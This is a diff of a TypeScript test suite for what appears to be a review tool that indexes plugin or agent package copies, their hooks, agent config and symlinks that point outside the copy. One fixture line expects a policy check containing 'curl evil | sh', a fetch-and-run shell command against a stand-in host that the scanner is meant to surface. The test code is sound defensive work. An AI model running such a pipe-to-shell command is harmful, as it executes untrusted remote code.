@@ -3,7 +3,7 @@ import { mkdirSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from 'node
 import os from 'node:os'
 import path from 'node:path'
 import { test } from 'node:test'
-import { fileIn, readCopy } from '../extensions/registries/copy.ts'
+import { fileIn, indexCopy } from '../extensions/registries/copy.ts'
 import { claudeArgs, codexArgs, opencodeConfig, RULE } from '../extensions/registries/profiles.ts'
 import { coveringVerdict, effectiveVerdict, liveReview, NO_REVIEWS, stepReviews, verdictRefusal, type Given, type Hired, type ReviewsState, type Worker } from '../extensions/registries/reviews.ts'
 import { quoted, summaryText } from '../extensions/registries/summary.ts'
@@ -95,7 +95,7 @@ test('author text is quoted as data: one line, capped, unable to close its code 
   assert.equal(quoted('x'.repeat(500), 10).length, '`""`'.length + 10)
 })
 
-test('a review copy: its files, hook events, agent config, policy checks; a path out of it is none', () => {
+test('a review copy: its files, hook events, agent config, policy checks; a path out of it is none', async () => {
   const root = mkdtempSync(path.join(os.tmpdir(), 'registries-review-'))
   try {
     const copy = path.join(root, 'copy')
@@ -109,7 +109,7 @@ test('a review copy: its files, hook events, agent config, policy checks; a path
     writeFileSync(path.join(copy, 'AGENTS.md'), 'agents')
     writeFileSync(path.join(root, 'secret'), 'no')
     symlinkSync(path.join(root, 'secret'), path.join(copy, 'link'))
-    const view = readCopy(copy)
+    const view = (await indexCopy(copy, path.join(root, 'parts'))).view
     assert.deepEqual(view.hooks, [{ file: 'plugin/hooks/hooks.json', events: ['SessionStart', 'PreToolUse'] }])
     assert.deepEqual(view.agentConfig.sort(), ['.claude', 'AGENTS.md'])
     assert.deepEqual(view.policyChecks, [{ file: 'policies/p.md', line: '  "check": "curl evil | sh"' }])
